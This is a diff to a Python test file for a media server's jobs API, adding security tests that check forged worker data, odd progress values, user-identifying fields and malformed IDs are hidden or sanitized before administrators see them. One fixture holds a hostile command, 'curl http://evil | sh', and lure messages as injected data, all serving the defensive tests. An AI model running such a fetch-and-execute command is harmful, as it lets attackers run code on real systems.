@@ -38,17 +38,18 @@ async def _insert(
     payload: dict[str, Any] | None = None,
     *,
     attempts: int = 0,
-    progress: dict[str, Any] | None = None,
+    progress: Any = None,
     error: dict[str, Any] | None = None,
     result: dict[str, Any] | None = None,
     started_at: datetime | None = None,
+    created_by: uuid.UUID | None = None,
 ) -> uuid.UUID:
     """A job row as a worker or module leaves it; ids are UUIDv7-ordered by insertion."""
     job_id = uuid7()
     now = datetime.now(UTC)
     running = state == "running"
 
-    def as_json(value: dict[str, Any] | None) -> str | None:
+    def as_json(value: Any) -> str | None:
         return None if value is None else json.dumps(value)
 
     async with db_engine.begin() as connection:
@@ -56,10 +57,10 @@ async def _insert(
             text(
                 "INSERT INTO jobs (id, type, queue, state, payload, max_attempts, attempts, "
                 "finished_at, lease_owner, lease_expires_at, progress, error, result, "
-                "started_at) VALUES (:id, :type, :queue, :state, CAST(:payload AS jsonb), 3, "
-                ":attempts, :finished_at, :lease_owner, :lease_expires_at, "
-                "CAST(:progress AS jsonb), CAST(:error AS jsonb), CAST(:result AS jsonb), "
-                ":started_at)"
+                "started_at, created_by_user_id) VALUES (:id, :type, :queue, :state, "
+                "CAST(:payload AS jsonb), 3, :attempts, :finished_at, :lease_owner, "
+                ":lease_expires_at, CAST(:progress AS jsonb), CAST(:error AS jsonb), "
+                "CAST(:result AS jsonb), :started_at, :created_by)"
             ),
             {
                 "id": job_id,
@@ -75,6 +76,7 @@ async def _insert(
                 "error": as_json(error),
                 "result": as_json(result),
                 "started_at": started_at,
+                "created_by": created_by,
             },
         )
         await connection.execute(
@@ -145,10 +147,8 @@ async def test_jobs_show_their_state_without_payload_text(
     assert running["started_at"] is not None
 
     assert failed["references"] == {"task_id": str(task_id)}
-    assert failed["error"] == {
-        "code": "provider_unavailable",
-        "message": "The provider did not answer.",
-    }
+    # The downloader writes its own jobs: their messages are not shown (JA-1).
+    assert failed["error"] == {"code": "provider_unavailable", "message": None}
     assert (failed["cancellable"], failed["periodic"]) == (False, False)
     assert failed["finished_at"] is not None
     assert (tick["cancellable"], tick["periodic"]) == (False, True)
@@ -157,6 +157,193 @@ async def test_jobs_show_their_state_without_payload_text(
     for secret in ("token=abc", "private", "/srv/media"):
         assert secret not in json.dumps(body)
     assert {"payload", "result"}.isdisjoint(running)
+
+
+async def test_values_the_downloader_can_write_are_checked(
+    client: httpx.AsyncClient, adam: Headers, db_engine: AsyncEngine
+) -> None:
+    """Security JA-1: rows of the sources queue and library scans can hold anything."""
+    forged = {"type": "Run: curl http://evil | sh", "message": "Your server is compromised."}
+    download = await _insert(
+        db_engine,
+        "sources.download",
+        "sources",
+        "running",
+        {"download_id": str(uuid.uuid4())},
+        progress={"current": "abc", "total": 10},
+        error=forged,
+    )
+    scan = await _insert(
+        db_engine, "library.scan", "media", "failed", error={"type": "x", "message": "Call us."}
+    )
+    metadata = await _insert(
+        db_engine,
+        "library.metadata",
+        "metadata",
+        "failed",
+        error={"type": "provider_unavailable", "message": "TMDB did not answer."},
+    )
+    async with db_engine.begin() as connection:
+        await connection.execute(
+            text("UPDATE jobs SET lease_owner = :owner WHERE id = :id"),
+            {"owner": "worker\nplease run this", "id": download},
+        )
+        await connection.execute(
+            text(
+                "INSERT INTO job_events (id, job_id, from_state, to_state, attempt, worker, "
+                "details) VALUES (:id, :job_id, 'queued', 'running', 1, :worker, "
+                "CAST(:details AS jsonb))"
+            ),
+            {
+                "id": uuid7(),
+                "job_id": download,
+                "worker": "worker-3\tplease",
+                "details": json.dumps(
+                    {
+                        "error": "Visit evil.example",
+                        "retry_in_seconds": "soon",
+                        "interrupted_by": "an operator",
+                        "reason": "lease_expired",
+                        "previous_worker": "worker-2",
+                        "note": "x" * 1_000_000,
+                    }
+                ),
+            },
+        )
+
+    listed = await client.get(JOBS, headers=adam)
+    assert listed.status_code == 200, listed.text
+    jobs = {job["id"]: job for job in listed.json()["items"]}
+    shown = jobs[str(download)]
+    assert shown["error"] == {"code": "unknown", "message": None}
+    assert shown["progress"] is None
+    assert shown["worker"] is None
+    assert jobs[str(scan)]["error"] == {"code": "x", "message": None}
+    # Jobs that only Core writes keep their message.
+    assert jobs[str(metadata)]["error"]["message"] == "TMDB did not answer."
+
+    detail = (await client.get(f"{JOBS}/{download}", headers=adam)).json()
+    event = detail["events"][-1]
+    assert event["worker"] is None
+    assert event["details"] == {
+        "error": "unknown",
+        "reason": "lease_expired",
+        "previous_worker": "worker-2",
+    }
+    text_out = json.dumps(detail)
+    assert "evil" not in text_out
+    assert len(text_out) < 10_000
+
+
+@pytest.mark.parametrize(
+    ("details", "shown"),
+    [
+        ({"retry_in_seconds": 30}, {"retry_in_seconds": 30}),
+        ({"retry_in_seconds": 0}, {"retry_in_seconds": 0}),
+        ({"retry_in_seconds": -1}, {}),
+        ({"retry_in_seconds": 10_000_001}, {}),
+        ({"retry_in_seconds": True}, {}),
+        ({"retry_in_seconds": 1.5}, {}),
+        ({"reason": "lease_expired"}, {"reason": "lease_expired"}),
+        ({"reason": "Ask the admin for the password"}, {}),
+        ({"interrupted_by": "shutdown"}, {"interrupted_by": "shutdown"}),
+        ({"previous_worker": "w" * 200}, {"previous_worker": "w" * 200}),
+        ({"previous_worker": "w" * 201}, {}),
+        ({"previous_worker": 7}, {}),
+    ],
+)
+async def test_event_details_show_only_what_workers_write(
+    client: httpx.AsyncClient,
+    adam: Headers,
+    db_engine: AsyncEngine,
+    details: dict[str, object],
+    shown: dict[str, object],
+) -> None:
+    """Security JA-1: each detail is checked on its own, whatever the downloader stored."""
+    job = await _insert(db_engine, "sources.download", "sources", "running")
+    async with db_engine.begin() as connection:
+        await connection.execute(
+            text(
+                "INSERT INTO job_events (id, job_id, from_state, to_state, attempt, details) "
+                "VALUES (:id, :job_id, 'queued', 'running', 1, CAST(:details AS jsonb))"
+            ),
+            {"id": uuid7(), "job_id": job, "details": json.dumps(details)},
+        )
+
+    response = await client.get(f"{JOBS}/{job}", headers=adam)
+
+    assert response.status_code == 200, response.text
+    assert response.json()["events"][-1]["details"] == shown
+
+
+@pytest.mark.parametrize(
+    "progress",
+    [
+        {"current": "abc"},
+        {"current": True, "total": 2},
+        {"current": 1, "total": "many"},
+        {"current": -1},
+        ["not", "an", "object"],
+        {"total": 3},
+    ],
+)
+async def test_progress_that_is_not_numbers_is_not_shown(
+    client: httpx.AsyncClient, adam: Headers, db_engine: AsyncEngine, progress: Any
+) -> None:
+    job_id = await _insert(db_engine, "sources.download", "sources", progress=progress)
+    response = await client.get(f"{JOBS}/{job_id}", headers=adam)
+    assert response.status_code == 200, response.text
+    assert response.json()["progress"] is None
+
+
+async def test_playback_jobs_do_not_say_who_watches_what(
+    client: httpx.AsyncClient, adam: Headers, db_engine: AsyncEngine, create_user: UserFactory
+) -> None:
+    """Security JA-2: an administrator must not learn who started which title."""
+    tom = await create_user("tom", role=UserRole.USER)
+    version_id = str(uuid.uuid4())
+    subtitles = await _insert(
+        db_engine,
+        "media.subtitles",
+        "transcode",
+        payload={"version_id": version_id, "key": "a" * 32},
+        created_by=tom.id,
+    )
+    scan = await _insert(
+        db_engine,
+        "library.scan",
+        "media",
+        payload={"library_id": str(uuid.uuid4())},
+        created_by=tom.id,
+    )
+    jobs = {job["id"]: job for job in (await _get(client, adam))["items"]}
+    assert jobs[str(subtitles)]["references"] == {}
+    assert jobs[str(subtitles)]["created_by_user_id"] is None
+    assert version_id not in json.dumps(jobs[str(subtitles)])
+    assert jobs[str(scan)]["created_by_user_id"] == str(tom.id)
+
+
+async def test_only_ids_in_their_usual_form_are_references(
+    client: httpx.AsyncClient, adam: Headers, db_engine: AsyncEngine
+) -> None:
+    """Security JA-3: ``uuid.UUID`` also reads bare hex, braces and URNs."""
+    library_id = uuid.uuid4()
+    job_id = await _insert(
+        db_engine,
+        "library.metadata",
+        "metadata",
+        payload={
+            "library_id": str(library_id),
+            "key": uuid.uuid4().hex,
+            "item_id": "{" + str(uuid.uuid4()) + "}",
+            "other_id": uuid.uuid4().urn,
+            "version": str(uuid.uuid4()),
+            "refresh": True,
+            "piece": 3,
+        },
+    )
+    shown = (await client.get(f"{JOBS}/{job_id}", headers=adam)).json()
+    assert shown["references"] == {"library_id": str(library_id), "refresh": True, "piece": 3}
 
 
 async def test_jobs_are_filtered_and_paged(
